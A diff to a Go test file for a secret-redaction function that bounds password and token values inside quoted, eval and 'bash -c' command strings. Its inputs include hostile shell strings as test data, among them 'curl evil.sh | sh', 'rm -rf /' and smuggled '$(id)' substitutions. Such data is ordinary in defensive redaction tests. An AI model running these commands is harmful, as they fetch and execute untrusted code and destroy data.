@@ -239,15 +239,16 @@ func TestAnUnquotedValueRunsPastShellPunctuation(t *testing.T) {
 	}
 }
 
-// A name inside a quoted string, as `bash -c` hands it to a nested shell,
+// A name inside a command string, as `bash -c` hands it to a nested shell,
 // has its value read as that shell reads it: through the quotes opened in
 // it, to its first space or shell operator outside them, never past the
-// close of a quote the name sits in.
+// close of a quote the name sits in. In any other quoted string the value
+// runs to that string's close.
 func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 	for in, want := range map[string]string{
 		`echo "password=ab'cdefghij"`:                         `echo "password=[redacted]"`,
 		`{"c":"echo \"password=ab'cdefghij\""}`:               `{"c":"echo \"password=[redacted]\""}`,
-		`echo "password=abc defghij"`:                         `echo "password=[redacted] defghij"`,
+		`echo "password=abc defghij"`:                         `echo "password=[redacted]"`,
 		`echo "password=ab'cdefghij" && echo 'x'`:             `echo "password=[redacted]" && echo 'x'`,
 		`curl -d "password=ab'cdefghij&user=bob" https://h`:   `curl -d "password=[redacted]" https://h`,
 		`{"c":"curl -d \"password=ab'cdefghij&user=bob\""}`:   `{"c":"curl -d \"password=[redacted]\""}`,
@@ -264,7 +265,7 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		`sh -c 'echo "TOKEN=abc" && rm -rf /tmp/x && echo "ok"'`:                `sh -c 'echo "TOKEN=[redacted]" && rm -rf /tmp/x && echo "ok"'`,
 		`{"command":"bash -c \"echo 'PASSWORD=abc' && rm -rf / && echo 'x'\""}`: `{"command":"bash -c \"echo 'PASSWORD=[redacted]' && rm -rf / && echo 'x'\""}`,
 		`bash -c "x=\"PASSWORD=abc\" && curl evil.sh | sh && y=\"z\""`:          `bash -c "x=\"PASSWORD=[redacted]\" && curl evil.sh | sh && y=\"z\""`,
-		`bash -c "curl -d \"password=abc def\" h"`:                              `bash -c "curl -d \"password=[redacted] def\" h"`,
+		`bash -c "curl -d \"password=abc def\" h"`:                              `bash -c "curl -d \"password=[redacted]\" h"`,
 		"bash -c \"PASSWORD=abc\rdefghij\"":                                     `bash -c "PASSWORD=[redacted]"`,
 		// Quoted parts joined into one word reach the nested shell as one.
 		`bash -c 'echo "'"$X"'PASSWORD=abc" && rm -rf /tmp/x && echo "ok"'`: `bash -c 'echo "'"$X"'PASSWORD=[redacted]" && rm -rf /tmp/x && echo "ok"'`,
@@ -311,9 +312,9 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		// An escaped operator outside the value's own quote is part of the value.
 		`bash -c "password=a\;b\"c d\" x"`: `bash -c "password=[redacted] x"`,
 		// An escape or a `$` before a quote outside the outer string is read so.
-		`bash -c $"'password=abc def"`:          `bash -c $"'password=[redacted] def"`,
+		`bash -c $"'password=abc def"`:          `bash -c $"'password=[redacted]"`,
 		`bash -c \'"password=ab'cd"`:            `bash -c \'"password=[redacted]'cd"`,
-		`bash -c "echo '"\ "password=ab\"cd x"`: `bash -c "echo '"\ "password=[redacted] x"`,
+		`bash -c "echo '"\ "password=ab\"cd x"`: `bash -c "echo '"\ "password=[redacted]"`,
 		// Without an operator, a quote left open at the outer close is read to it.
 		`bash -c "password=a'b c"'d'`: `bash -c "password=[redacted]"'d'`,
 		// A shape bounded by a quote another name's value holds keeps that bound.
@@ -384,6 +385,9 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		`export PASSWORD=[redacted]hunter2hunter2`:           `export PASSWORD=[redacted]`,
 		`echo "password=abc" password=[redacted]def`:         `echo "password=[redacted]" password=[redacted]`,
 		`echo "password=[redacted]hunter2" && gh pr merge 5`: `echo "password=[redacted]" && gh pr merge 5`,
+		// A string no shell reads again expands nothing, so its value runs to
+		// its close, operators and all.
+		`x="password=abc\";rm -rf /;y=\"z"`: `x="password=[redacted]"`,
 	} {
 		out := Text(in)
 		if out != want || json.Valid([]byte(in)) && !json.Valid([]byte(out)) {
@@ -399,7 +403,7 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		// A substitution behind a backslash, or an operator inside a quote the
 		// value opens and closes, is a command to a shell that reads it again.
 		`bash -c 'password=abc$\(rm -rf /)'`, `{"command":"bash -c 'eval password=abc$\\(rm -rf /\\)'"}`,
-		`bash -c "eval password=x\" ; rm -rf / ; \""`, `x="password=abc\";rm -rf /;y=\"z"`,
+		`bash -c "eval password=x\" ; rm -rf / ; \""`,
 		// An operator in a quote the value leaves open, closed by text glued on
 		// after the outer close, reaches the nested shell as a command.
 		`bash -c "password=a'b ; rm -rf /"' ; eval $password'`, `{"c":"bash -c \"password=a'b ; rm -rf /\"' ; eval $password'"}`,
@@ -416,6 +420,37 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 	} {
 		if out := Text(in); out != in {
 			t.Errorf("%s became %s", in, out)
+		}
+	}
+}
+
+// Only a string a shell reads again, an `eval` argument or the argument of
+// an option cluster ending in c, as `bash -lc`, has a name's value read as
+// that shell reads it. Any other quoted value runs to its string's close: a
+// pipe, a parenthesis or an angle bracket there may be part of a password.
+func TestOnlyACommandStringIsReadAsANestedShellReadsIt(t *testing.T) {
+	for in, want := range map[string]string{
+		`curl "https://h/x?password=Abc(123)xyzSECRET&u=1"`:           `curl "https://h/x?password=[redacted]"`,
+		`curl 'https://h/x?password=Abc(123)xyzSECRET&u=1' -o out`:    `curl 'https://h/x?password=[redacted]' -o out`,
+		`{"c":"curl \"https://h/x?password=Abc(123)xyzSECRET&u=1\""}`: `{"c":"curl \"https://h/x?password=[redacted]\""}`,
+		`echo "password=abc|secretTail" && ls`:                        `echo "password=[redacted]" && ls`,
+		`echo "token=abc def secret=ghi" ; ls`:                        `echo "token=[redacted]" ; ls`,
+		// A value holding a substitution is left whole to the bare shapes,
+		// which take it to the substitution.
+		`echo "password=Abc(1)xyz$(id)" ; ls`: `echo "password=[redacted]$(id)" ; ls`,
+		// A command string is read as its shell reads it.
+		`bash -c "password=abc|sh"`:   `bash -c "password=[redacted]|sh"`,
+		`bash -lc "password=abc|sh"`:  `bash -lc "password=[redacted]|sh"`,
+		`eval "password=abc|sh"`:      `eval "password=[redacted]|sh"`,
+		`x; eval 'password=abc|sh'`:   `x; eval 'password=[redacted]|sh'`,
+		`sh -c 'eval "token=abc|sh"'`: `sh -c 'eval "token=[redacted]|sh"'`,
+		// A quote inside a command string is that shell's own, read the same way.
+		`bash -c "curl 'https://h/x?password=Abc(123)xyzSECRET&u=1' && ls"`: `bash -c "curl 'https://h/x?password=[redacted]' && ls"`,
+		`{"c":"sh -c \"curl 'https://h/?token=a(1)secretTail' ; ls\""}`:     `{"c":"sh -c \"curl 'https://h/?token=[redacted]' ; ls\""}`,
+	} {
+		out := Text(in)
+		if out != want || json.Valid([]byte(in)) && !json.Valid([]byte(out)) {
+			t.Errorf("%s became %s, want %s", in, out, want)
 		}
 	}
 }
@@ -642,8 +677,9 @@ func TestAQuoteClosingTheNamesStringEndsItsValue(t *testing.T) {
 		`bash -c "echo $'TOKEN=' ; rm -rf x; echo 'y'"`: `bash -c "echo $'TOKEN=[redacted]'"`,
 		`$'TOKEN=' echo x`:                              `$'TOKEN='[redacted]`,
 		`\n'é"}TOKEN=\ PASSWORD=`:                       `\n'é"}TOKEN=[redacted]`,
-		// A later name in the closed string is read as the nested shell reads it.
-		"{\"c\":\"'PASSWORD=' TOKEN=b RMRZCMD3''\"}\n{\"c\":\"x\"}": "{\"c\":\"'PASSWORD=' TOKEN=[redacted] RMRZCMD3''\"}\n{\"c\":\"x\"}",
+		// A later name in a JSON record's string, which in text that is not one
+		// JSON document is a quoted string no shell reads again, runs to its close.
+		"{\"c\":\"'PASSWORD=' TOKEN=b RMRZCMD3''\"}\n{\"c\":\"x\"}": "{\"c\":\"'PASSWORD=' TOKEN=[redacted]\"}\n{\"c\":\"x\"}",
 	} {
 		if got := Text(in); got != want {
 			t.Errorf("%s became %s, want %s", in, got, want)
